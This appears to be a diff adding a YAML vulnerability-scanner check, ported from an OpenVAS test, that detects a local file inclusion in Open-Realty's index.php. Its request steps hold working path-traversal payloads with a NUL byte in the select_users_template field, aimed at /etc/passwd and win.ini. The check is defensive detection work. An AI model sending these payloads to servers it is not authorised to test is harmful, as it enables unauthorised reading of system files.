@@ -1,0 +1,145 @@
+# Open-Realty select_users_template local file inclusion (no CVE)
+#
+# index.php of Open-Realty builds the path of a template from the "select_users_template" form field, so
+# "../" sequences followed by a NUL byte read arbitrary files.
+#
+# Detection (QoD 75, read-only), per install folder (/open-realty, /openrealty, web root):
+#   1. GET <dir>/index.php: 200 and an Open-Realty generator tag or "Powered by ... Open-Realty" footer (gate).
+#   2. POST <dir>/index.php with select_users_template=../../../../../../../../../../../../../../../etc/passwd%00
+#      (or windows/win.ini): the reply must contain a passwd root line ("root:...:0:0") or the win.ini section
+#      "[fonts]"/"[extensions]".
+#   3. Control: the same request for a random absent file must not return that marker.
+# Only the matching line is recorded, never the file body.
+#
+# Ported from OpenVAS/Greenbone NVT 2012/gb_open_realty_52296.nasl (GPL-2.0-only); improvement: the status
+# checks and the absent-file control.
+uid: 4fff2d7a-1c36-4526-a24f-abf14cc3693e
+name: "Open-Realty select_users_template local file inclusion"
+description: |
+  Open-Realty builds the path of a template from the select_users_template form field of index.php without
+  removing "../" sequences or a trailing NUL byte. The check identifies the product from its index page under
+  /open-realty, /openrealty and the web root, then posts a traversal for /etc/passwd and for windows/win.ini
+  and reports the server when a reply contains the root account line or the win.ini section header. The same
+  request for a random absent file must not return the marker. Only the matching line is recorded.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [open-realty, php, lfi, path-traversal, file-read]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.securityfocus.com/bid/52296"
+  # OpenVAS/Greenbone NASL 2012/gb_open_realty_52296.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen
+    action: script
+    store_as: rnd
+    code: |
+      #{ name: "noctis" + rand_str(10) }
+
+  - id: init-gate
+    action: set_var
+    var_name: gate
+    var_value: {status: 0, body: ""}
+    loop:
+      over: ["/open-realty", "/openrealty", ""]
+      var: adir
+
+  - id: init-lin
+    action: set_var
+    var_name: lin
+    var_value: {status: 0, body: ""}
+
+  - id: init-win
+    action: set_var
+    var_name: win
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: ""}
+
+  - id: gate
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{adir}}/index.php"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: gate
+
+  - id: lin
+    action: http_request
+    method: POST
+    port: "{{port}}"
+    path: "{{adir}}/index.php"
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "select_users_template=../../../../../../../../../../../../../../../etc/passwd%00"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    condition: 'gate.status == 200 && type_of(gate.body) == "string" && (stridx(gate.body, "content=\"Open-Realty\"") >= 0 || ereg("Powered by.*Open-Realty", gate.body))'
+    store_as: lin
+
+  - id: win
+    action: http_request
+    method: POST
+    port: "{{port}}"
+    path: "{{adir}}/index.php"
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "select_users_template=../../../../../../../../../../../../../../../windows/win.ini%00"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    condition: 'gate.status == 200 && type_of(gate.body) == "string" && (stridx(gate.body, "content=\"Open-Realty\"") >= 0 || ereg("Powered by.*Open-Realty", gate.body))'
+    store_as: win
+
+  - id: ctl
+    action: http_request
+    method: POST
+    port: "{{port}}"
+    path: "{{adir}}/index.php"
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "select_users_template=../../../../../../../../../../../../../../../etc/{{rnd.name}}%00"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    condition: 'gate.status == 200 && type_of(gate.body) == "string" && (stridx(gate.body, "content=\"Open-Realty\"") >= 0 || ereg("Powered by.*Open-Realty", gate.body))'
+    store_as: ctl
+
+  - id: check
+    action: script
+    code: |
+      let bl = if type_of(lin.body) == "string" { lin.body } else { "" };
+      let bw = if type_of(win.body) == "string" { win.body } else { "" };
+      let bc = if type_of(ctl.body) == "string" { ctl.body } else { "" };
+      let m = eregmatch("(root:[^:\\n]*:0:0[^\\n]*)", bl);
+      let line = if lin.status == 200 && m.len() > 1 { m[1] } else { "" };
+      let w = if win.status == 200 && ereg("\\[(fonts|extensions)\\]", bw) { "[win.ini]" } else { "" };
+      let ctl_clean = ctl.status > 0 && !ereg("root:[^:\\n]*:0:0", bc) && !ereg("\\[(fonts|extensions)\\]", bc);
+      let found = if line != "" { line } else { w };
+      #{ ok: found != "" && ctl_clean, found: found }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "Open-Realty select_users_template local file inclusion"
+        description: "A POST to index.php with a ../ sequence and a NUL byte in select_users_template returned the content of a system file, while the same request for a random absent file did not."
+        remediation: "Upgrade Open-Realty to a fixed release and restrict access to the application."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "POST {{adir}}/index.php select_users_template=../../../../../<system file>%00 returned: {{res.found}}"
+      stop: true
